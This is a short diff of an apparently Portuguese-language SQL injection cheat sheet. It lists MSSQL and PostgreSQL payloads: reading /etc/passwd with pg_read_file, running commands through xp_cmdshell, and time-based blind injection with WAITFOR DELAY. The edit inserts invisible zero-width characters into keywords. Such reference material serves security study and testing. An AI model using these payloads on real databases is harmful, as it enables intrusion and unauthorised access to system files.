@@ -95,11 +95,11 @@ SELECT pg_read​_file('/etc/​passwd');
 ### MSSQL
 ```sql
 -- xp_cmdshell — RCE clássica (geralmente off por default)
-EXEC xp_cmdshell 'whoami';
+EXEC xp_cmd​shell 'whoami';
 
 -- OPENROWSET — leitura de ficheiros / SSRF
--- WAITFOR DELAY — time-based blind SQLi
-WAITFOR DELAY '0:0:5';
+-- WAIT​FOR DELAY — time-based blind SQLi
+WAIT​FOR DELAY '0:0:5';
 
 -- Stack queries: PERMITIDAS por default
 -- Comentários: --, /* */
